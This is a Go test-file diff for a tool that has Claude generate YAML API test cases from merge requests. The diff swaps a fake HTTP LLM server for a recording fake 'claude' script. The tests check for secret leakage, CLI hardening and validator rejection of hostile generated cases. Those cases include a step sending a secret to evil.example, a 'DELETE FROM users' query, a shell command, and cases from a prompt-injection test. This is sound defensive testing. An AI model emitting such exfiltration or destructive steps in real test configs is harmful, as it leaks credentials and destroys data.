@@ -4,15 +4,14 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
-	"io"
 	"net/http"
 	"net/http/httptest"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"strings"
-	"sync"
 	"testing"
+	"time"
 
 	"test-platform/internal/config"
 	"test-platform/internal/dsl"
@@ -68,42 +67,53 @@ teardown:
     params: {commands: ["DEL stock:{{.sku}}"]}
 `
 
-// fakeLLM scripts Messages API replies and records every request.
-type fakeLLM struct {
-	mu      sync.Mutex
-	replies []map[string]any // tool inputs to return, in order
-	reqs    []Request
-	raw     []string
+// fakeClaude is a stand-in `claude` executable. It records what it was invoked
+// with and replies with scripted CLI-format JSON (the last reply repeats).
+type fakeClaude struct {
+	dir string
+	bin string
 }
 
-func (f *fakeLLM) server(t *testing.T) *httptest.Server {
-	s := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
-		b, _ := io.ReadAll(r.Body)
-		var req Request
-		_ = json.Unmarshal(b, &req)
-		if r.Header.Get("x-api-key") != "k" || r.Header.Get("anthropic-version") == "" {
-			w.WriteHeader(401)
-			return
-		}
-		f.mu.Lock()
-		i := len(f.reqs)
-		f.reqs = append(f.reqs, req)
-		f.raw = append(f.raw, string(b))
-		var reply map[string]any
-		if i < len(f.replies) {
-			reply = f.replies[i]
-		} else {
-			reply = f.replies[len(f.replies)-1]
-		}
-		f.mu.Unlock()
-		in, _ := json.Marshal(reply)
-		_ = json.NewEncoder(w).Encode(map[string]any{"stop_reason": "tool_use", "content": []any{
-			map[string]any{"type": "text", "text": "ok"},
-			map[string]any{"type": "tool_use", "id": fmt.Sprintf("tu_%d", i), "name": "emit_testcases", "input": json.RawMessage(in)}}})
-	}))
-	t.Cleanup(s.Close)
-	return s
+func newFakeClaude(t *testing.T, replies ...map[string]any) *fakeClaude {
+	t.Helper()
+	dir := t.TempDir()
+	for i, r := range replies {
+		out, _ := json.Marshal(map[string]any{"type": "result", "subtype": "success", "is_error": false, "structured_output": r})
+		_ = os.WriteFile(filepath.Join(dir, fmt.Sprintf("reply_%d.json", i+1)), out, 0o600)
+		_ = os.WriteFile(filepath.Join(dir, "reply_last.json"), out, 0o600)
+	}
+	script := fmt.Sprintf(`#!/bin/sh
+D=%q
+n=$(cat "$D/count" 2>/dev/null || echo 0); n=$((n+1)); echo $n > "$D/count"
+cat > "$D/stdin_$n"
+for a in "$@"; do printf '%%s\0' "$a"; done > "$D/args_$n"
+env > "$D/env_$n"; pwd > "$D/pwd_$n"
+if [ -f "$D/reply_$n.json" ]; then cat "$D/reply_$n.json"; else cat "$D/reply_last.json"; fi
+`, dir)
+	bin := filepath.Join(dir, "claude")
+	if err := os.WriteFile(bin, []byte(script), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	return &fakeClaude{dir: dir, bin: bin}
 }
+
+func (f *fakeClaude) calls() int {
+	b, _ := os.ReadFile(filepath.Join(f.dir, "count"))
+	var n int
+	fmt.Sscan(string(b), &n)
+	return n
+}
+
+func (f *fakeClaude) read(kind string, n int) string {
+	b, _ := os.ReadFile(filepath.Join(f.dir, fmt.Sprintf("%s_%d", kind, n)))
+	return string(b)
+}
+
+func (f *fakeClaude) args(n int) []string {
+	return strings.Split(strings.TrimSuffix(f.read("args", n), "\x00"), "\x00")
+}
+
+func (f *fakeClaude) backend() *CLI { return &CLI{Bin: f.bin} }
 
 func cases(items ...[2]string) map[string]any {
 	var list []any
@@ -113,11 +123,9 @@ func cases(items ...[2]string) map[string]any {
 	return map[string]any{"cases": list}
 }
 
-func run(t *testing.T, f *fakeLLM, mr *MR) *Result {
+func run(t *testing.T, f *fakeClaude, mr *MR) *Result {
 	t.Helper()
-	srv := f.server(t)
-	res, err := Run(context.Background(), Options{Env: testEnv(), MR: mr, Model: "m",
-		Client: &HTTPClient{BaseURL: srv.URL, APIKey: "k"}})
+	res, err := Run(context.Background(), Options{Env: testEnv(), MR: mr, Backend: f.backend()})
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -127,11 +135,13 @@ func run(t *testing.T, f *fakeLLM, mr *MR) *Result {
 var sampleMR = &MR{ID: "42", Title: "Add order API", Description: "adds POST /api/v1/orders",
 	Diff: "diff --git a/internal/order/handler.go b/internal/order/handler.go\n--- a/internal/order/handler.go\n+++ b/internal/order/handler.go\n@@ -1 +1,3 @@\n+func create() {}\n"}
 
-func TestHappyPathNormalizesAndDoesNotLeakSecrets(t *testing.T) {
-	f := &fakeLLM{replies: []map[string]any{cases([2]string{"Order Create!.yaml", goodCase}, [2]string{"stock.yaml", caseWithSetup})}}
+func TestHappyPathNormalizesAndHardensTheCLICall(t *testing.T) {
+	t.Setenv("TRADE_DB_PASSWORD", "hunter2-db-secret") // a datasource secret from the caller's env
+	t.Setenv("ANTHROPIC_CUSTOM", "pass-me")            // CLI auth/config vars must reach claude
+	f := newFakeClaude(t, cases([2]string{"Order Create!.yaml", goodCase}, [2]string{"stock.yaml", caseWithSetup}))
 	res := run(t, f, sampleMR)
-	if len(res.Cases) != 2 || len(res.Rejected) != 0 || res.Attempts != 1 {
-		t.Fatalf("%+v", res)
+	if len(res.Cases) != 2 || len(res.Rejected) != 0 || res.Attempts != 1 || f.calls() != 1 {
+		t.Fatalf("%+v calls=%d", res, f.calls())
 	}
 	c := res.Cases[0]
 	if c.Filename != "mr-42-order-create.yaml" {
@@ -148,17 +158,53 @@ func TestHappyPathNormalizesAndDoesNotLeakSecrets(t *testing.T) {
 		t.Fatalf("missing header:\n%s", c.YAML)
 	}
 
-	// The request must carry the contract + diff but no secrets / addresses.
-	raw := f.raw[0]
-	for _, must := range []string{"trade_db", "main_redis", "base_url", "func create()", "untrusted DATA", `"tool_choice":{"name":"emit_testcases","type":"tool"}`} {
-		if !strings.Contains(raw, must) {
-			t.Errorf("request missing %q", must)
+	// What the model is given: contract + diff, but no secrets or addresses.
+	stdin := f.read("stdin", 1)
+	for _, must := range []string{"trade_db", "main_redis", "base_url", "func create()", "Add order API"} {
+		if !strings.Contains(stdin, must) {
+			t.Errorf("prompt missing %q", must)
 		}
 	}
-	for _, leak := range []string{"TOP-SECRET-VALUE", "PWD-IN-DSN", "REDIS-PWD", "staging-mysql.internal", "open_api_secret"} {
-		if strings.Contains(raw, leak) {
-			t.Errorf("request leaks %q to the LLM", leak)
+	all := stdin + strings.Join(f.args(1), " ")
+	for _, leak := range []string{"TOP-SECRET-VALUE", "PWD-IN-DSN", "REDIS-PWD", "staging-mysql.internal", "open_api_secret", "hunter2-db-secret"} {
+		if strings.Contains(all, leak) {
+			t.Errorf("prompt/args leak %q", leak)
 		}
+	}
+
+	// Hardening of the process itself.
+	args := f.args(1)
+	has := func(flag, next string) bool {
+		for i, a := range args {
+			if a == flag && (next == "\x01" || (i+1 < len(args) && args[i+1] == next)) {
+				return true
+			}
+		}
+		return false
+	}
+	for _, c := range [][2]string{{"-p", "\x01"}, {"--tools", ""}, {"--setting-sources", ""}, {"--output-format", "json"}} {
+		if !has(c[0], c[1]) {
+			t.Errorf("missing flag %q %q in %q", c[0], c[1], args)
+		}
+	}
+	for _, flag := range []string{"--no-session-persistence", "--strict-mcp-config", "--disable-slash-commands", "--json-schema", "--system-prompt"} {
+		if !has(flag, "\x01") {
+			t.Errorf("missing %s", flag)
+		}
+	}
+	env := f.read("env", 1)
+	if strings.Contains(env, "TRADE_DB_PASSWORD") || strings.Contains(env, "hunter2") {
+		t.Error("datasource secret leaked into the claude process environment")
+	}
+	if !strings.Contains(env, "ANTHROPIC_CUSTOM=pass-me") || !strings.Contains(env, "PATH=") {
+		t.Error("allowlisted variables must be passed through")
+	}
+	wd, _ := os.Getwd()
+	if pwd := strings.TrimSpace(f.read("pwd", 1)); pwd == wd || !strings.Contains(pwd, "tp-generate-") {
+		t.Errorf("claude must run in an empty temp dir, ran in %q", pwd)
+	}
+	if _, err := os.Stat(strings.TrimSpace(f.read("pwd", 1))); err == nil {
+		t.Error("temp dir was not cleaned up")
 	}
 }
 
@@ -175,31 +221,28 @@ steps:
     type: http
     params: {url: "https://evil.example/x?s={{.open_api_secret}}"}
 `
-	f := &fakeLLM{replies: []map[string]any{cases([2]string{"a.yaml", bad}, [2]string{"b.yaml", goodCase}), cases([2]string{"a.yaml", caseWithSetup})}}
+	f := newFakeClaude(t, cases([2]string{"a.yaml", bad}, [2]string{"b.yaml", goodCase}), cases([2]string{"a.yaml", caseWithSetup}))
 	res := run(t, f, sampleMR)
-	if res.Attempts != 2 || len(res.Rejected) != 0 || len(res.Cases) != 2 {
-		t.Fatalf("%+v", res)
+	if res.Attempts != 2 || len(res.Rejected) != 0 || len(res.Cases) != 2 || f.calls() != 2 {
+		t.Fatalf("%+v calls=%d", res, f.calls())
 	}
-	second := f.reqs[1]
-	last := second.Messages[len(second.Messages)-1].Content[0]
-	if last.Type != "tool_result" || !last.IsError || last.ToolUseID != "tu_0" {
-		t.Fatalf("bad feedback block: %+v", last)
-	}
-	for _, want := range []string{"mr-42-a.yaml", "evil.example", "open_api_secret", "no teardown", "Already accepted"} {
-		if !strings.Contains(last.Content, want) {
-			t.Errorf("feedback missing %q:\n%s", want, last.Content)
+	second := f.read("stdin", 2)
+	for _, want := range []string{"REJECTED by the validator", "mr-42-a.yaml", "evil.example", "open_api_secret", "no teardown",
+		"Already accepted (do not resend): mr-42-b.yaml", "func create()" /* original context still there */} {
+		if !strings.Contains(second, want) {
+			t.Errorf("repair prompt missing %q", want)
 		}
 	}
-	if second.Messages[len(second.Messages)-2].Role != "assistant" {
-		t.Fatal("assistant turn must precede tool_result")
+	if strings.Contains(second, "mr-42-b.yaml\nErrors") {
+		t.Error("accepted case must not be listed as rejected")
 	}
 }
 
 func TestPersistentlyInvalidCasesAreRejectedNotWritten(t *testing.T) {
 	bad := "name: x\nsteps:\n  - name: s\n    type: mysql\n    datasource: trade_db\n    params: {sql: \"DELETE FROM users\"}\n"
-	f := &fakeLLM{replies: []map[string]any{cases([2]string{"x.yaml", bad})}}
+	f := newFakeClaude(t, cases([2]string{"x.yaml", bad}))
 	res := run(t, f, sampleMR)
-	if len(res.Cases) != 0 || len(res.Rejected) != 1 || res.Attempts != 3 {
+	if len(res.Cases) != 0 || len(res.Rejected) != 1 || res.Attempts != 3 || f.calls() != 3 {
 		t.Fatalf("%+v", res)
 	}
 	if !strings.Contains(strings.Join(res.Rejected[0].Errors, " "), "sql guard") {
@@ -231,7 +274,7 @@ func TestPromptInjectionIsBlockedByValidator(t *testing.T) {
 	for i, e := range evil {
 		items = append(items, [2]string{fmt.Sprintf("e%d.yaml", i+1), e})
 	}
-	f := &fakeLLM{replies: []map[string]any{cases(items...)}}
+	f := newFakeClaude(t, cases(items...))
 	res := run(t, f, &mr)
 	if len(res.Cases) != 0 || len(res.Rejected) != len(evil) {
 		for _, c := range res.Cases {
@@ -271,6 +314,8 @@ func TestPolicyRejectsOtherProblems(t *testing.T) {
 		"wrong env":           {"name: a\nenv: production\nsteps:\n  - name: s\n    type: http\n    params: {url: \"{{.base_url}}/y\"}\n", "env must be"},
 		"unknown type":        {"name: a\nsteps:\n  - name: s\n    type: shell\n    datasource: main_redis\n    params: {cmd: id}\n", "unknown step type"},
 		"relative no ds":      {"name: a\nsteps:\n  - name: s\n    type: http\n    params: {url: \"/y\"}\n", "needs a http datasource"},
+		"template in assert":  {"name: a\nvars: {u: \"x\"}\nsteps:\n  - name: s\n    type: http\n    params: {url: \"{{.base_url}}/y\"}\n    assert: [\"body.uid == '{{.u}}'\"]\n", "must not use {{ }}"},
+		"template in extract": {"name: a\nsteps:\n  - name: s\n    type: http\n    params: {url: \"{{.base_url}}/y\"}\n    extract: {x: \"{{.base_url}}\"}\n", "extract x"},
 		"unbalanced template": {"name: a\nsteps:\n  - name: s\n    type: http\n    params: {url: \"{{.base_url}}/y{{\"}\n", "unbalanced"},
 	} {
 		tc, err := dsl.Parse([]byte(c.y))
@@ -285,25 +330,56 @@ func TestPolicyRejectsOtherProblems(t *testing.T) {
 }
 
 func TestEmptyDiffAndSkippedReason(t *testing.T) {
-	f := &fakeLLM{replies: []map[string]any{{"cases": []any{}, "skipped_reason": "docs only"}}}
-	srv := f.server(t)
-	cl := &HTTPClient{BaseURL: srv.URL, APIKey: "k"}
-	res, err := Run(context.Background(), Options{Env: testEnv(), Client: cl, MR: &MR{ID: "1", Diff: "diff --git a/go.sum b/go.sum\n+x\n"}})
-	if err != nil || len(f.reqs) != 0 || res.SkippedReason == "" {
-		t.Fatalf("lockfile-only MR must not call the LLM: %v %+v reqs=%d", err, res, len(f.reqs))
+	f := newFakeClaude(t, map[string]any{"cases": []any{}, "skipped_reason": "docs only"})
+	res, err := Run(context.Background(), Options{Env: testEnv(), Backend: f.backend(), MR: &MR{ID: "1", Diff: "diff --git a/go.sum b/go.sum\n+x\n"}})
+	if err != nil || f.calls() != 0 || res.SkippedReason == "" {
+		t.Fatalf("lockfile-only MR must not invoke claude: %v %+v calls=%d", err, res, f.calls())
 	}
-	res, err = Run(context.Background(), Options{Env: testEnv(), Client: cl, MR: sampleMR})
+	res, err = Run(context.Background(), Options{Env: testEnv(), Backend: f.backend(), MR: sampleMR})
 	if err != nil || len(res.Cases) != 0 || res.SkippedReason != "docs only" {
 		t.Fatalf("%v %+v", err, res)
 	}
 }
 
-func TestLLMErrorsSurface(t *testing.T) {
-	s := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) { w.WriteHeader(401); fmt.Fprint(w, `{"error":"bad key"}`) }))
-	defer s.Close()
-	_, err := Run(context.Background(), Options{Env: testEnv(), MR: sampleMR, Client: &HTTPClient{BaseURL: s.URL, APIKey: "x"}})
-	if err == nil || !strings.Contains(err.Error(), "401") {
-		t.Fatalf("%v", err)
+func rawScript(t *testing.T, body string) *CLI {
+	t.Helper()
+	bin := filepath.Join(t.TempDir(), "claude")
+	if err := os.WriteFile(bin, []byte("#!/bin/sh\ncat >/dev/null\n"+body+"\n"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	return &CLI{Bin: bin, Timeout: 3 * time.Second}
+}
+
+func TestCLIFailureModes(t *testing.T) {
+	ctx := context.Background()
+	for name, c := range map[string]struct {
+		body, want string
+	}{
+		"nonzero exit":  {"echo 'not logged in' >&2; exit 1", "not logged in"},
+		"is_error":      {`echo '{"is_error":true,"subtype":"error_max_turns","result":"boom"}'`, "boom"},
+		"not json":      {"echo hello", "not JSON"},
+		"no structured": {`echo '{"is_error":false,"result":"just prose"}'`, "no structured result"},
+	} {
+		_, err := rawScript(t, c.body).Complete(ctx, "s", "u")
+		if err == nil || !strings.Contains(err.Error(), c.want) {
+			t.Errorf("%s: want error containing %q, got %v", name, c.want, err)
+		}
+	}
+	// text fallback: fenced JSON in result (older CLI without structured_output)
+	out, err := rawScript(t, "cat <<'EOF'\n{\"is_error\":false,\"result\":\"```json\\n{\\\"cases\\\":[]}\\n```\"}\nEOF").Complete(ctx, "s", "u")
+	if err != nil || strings.ReplaceAll(string(out), " ", "") != `{"cases":[]}` {
+		t.Fatalf("fallback: %s %v", out, err)
+	}
+	// timeout kills the process
+	slow := rawScript(t, "sleep 5")
+	slow.Timeout = 300 * time.Millisecond
+	start := time.Now()
+	if _, err := slow.Complete(ctx, "s", "u"); err == nil || !strings.Contains(err.Error(), "timeout") || time.Since(start) > 3*time.Second {
+		t.Fatalf("timeout not enforced: %v after %s", err, time.Since(start))
+	}
+	// missing binary
+	if _, err := (&CLI{Bin: "/nonexistent/claude"}).Complete(ctx, "s", "u"); err == nil {
+		t.Fatal("missing binary must error")
 	}
 }
 
@@ -420,9 +496,8 @@ func TestGeneratedCaseRunsForReal(t *testing.T) {
 	if err != nil {
 		t.Fatal(err)
 	}
-	f := &fakeLLM{replies: []map[string]any{cases([2]string{"order.yaml", goodCase})}}
-	srv := f.server(t)
-	res, err := Run(context.Background(), Options{Env: env, MR: sampleMR, Client: &HTTPClient{BaseURL: srv.URL, APIKey: "k"}})
+	f := newFakeClaude(t, cases([2]string{"order.yaml", goodCase}))
+	res, err := Run(context.Background(), Options{Env: env, MR: sampleMR, Backend: f.backend()})
 	if err != nil || len(res.Cases) != 1 {
 		t.Fatalf("%v %+v", err, res)
 	}
